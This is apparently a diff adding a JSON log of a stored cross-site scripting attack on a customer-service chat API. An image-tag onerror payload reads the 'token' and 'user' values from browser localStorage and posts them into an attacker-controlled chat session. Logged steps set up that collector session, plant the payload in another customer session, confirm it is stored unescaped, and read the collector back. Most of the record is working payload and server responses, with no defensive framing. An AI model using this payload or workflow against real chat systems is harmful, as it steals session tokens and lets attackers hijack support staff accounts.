@@ -1,0 +1,106 @@
+{
+ "ts_utc": "2026-12-17T10:43:02Z",
+ "payload": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">",
+ "steps": [
+  {
+   "tag": "init_collector",
+   "method": "POST",
+   "path": "/api/chat/send",
+   "status": 200,
+   "ms": 428,
+   "body": {
+    "code": 0,
+    "msg": "发送成功",
+    "data": {
+     "id": 32465,
+     "messageId": 32465,
+     "sessionKey": "pz2026_wbxscol_@xk5520",
+     "sessionId": "pz2026_wbxscol_@xk5520",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "COL_INIT",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 18:43:03"
+    }
+   }
+  },
+  {
+   "tag": "plant_kftzc",
+   "method": "POST",
+   "path": "/api/chat/send",
+   "status": 200,
+   "ms": 565,
+   "body": {
+    "code": 0,
+    "msg": "发送成功",
+    "data": {
+     "id": 32466,
+     "messageId": 32466,
+     "sessionKey": "pz2026_wbxskft_kftzc",
+     "sessionId": "pz2026_wbxskft_kftzc",
+     "sender": "customer",
+     "speakerType": 1,
+     "content": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">",
+     "messageType": "text",
+     "imagePath": null,
+     "isRead": false,
+     "createdAt": "2026-12-17 18:43:05"
+    }
+   }
+  },
+  {
+   "tag": "verify_msgs",
+   "method": "GET",
+   "path": "/api/chat/messages?sessionId=pz2026_wbxskft_kftzc&viewerType=customer",
+   "status": 200,
+   "ms": 835,
+   "body": {
+    "code": 0,
+    "msg": "success",
+    "data": [
+     {
+      "id": 32466,
+      "messageId": 32466,
+      "sessionKey": "pz2026_wbxskft_kftzc",
+      "sessionId": "pz2026_wbxskft_kftzc",
+      "sender": "customer",
+      "speakerType": 1,
+      "content": "<img src=x onerror=\"this.onerror=null;try{var t=String(localStorage.getItem('token'));var u=String(localStorage.getItem('user'));fetch('/api/chat/send',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({sessionId:'pz2026_wbxscol_@xk5520',agentAccount:'@xk5520',speakerType:1,customerName:'pz2026_wbxscol',content:'TK#'+t+'#U#'+u})})}catch(e){}\">",
+      "messageType": "text",
+      "imagePath": null,
+      "isRead": false,
+      "createdAt": "2026-12-17 18:43:05"
+     }
+    ]
+   }
+  },
+  {
+   "tag": "read_collector",
+   "method": "GET",
+   "path": "/api/chat/messages?sessionId=pz2026_wbxscol_@xk5520&viewerType=customer",
+   "status": 200,
+   "ms": 531,
+   "body": {
+    "code": 0,
+    "msg": "success",
+    "data": [
+     {
+      "id": 32465,
+      "messageId": 32465,
+      "sessionKey": "pz2026_wbxscol_@xk5520",
+      "sessionId": "pz2026_wbxscol_@xk5520",
+      "sender": "customer",
+      "speakerType": 1,
+      "content": "COL_INIT",
+      "messageType": "text",
+      "imagePath": null,
+      "isRead": false,
+      "createdAt": "2026-12-17 18:43:03"
+     }
+    ]
+   }
+  }
+ ]
+}
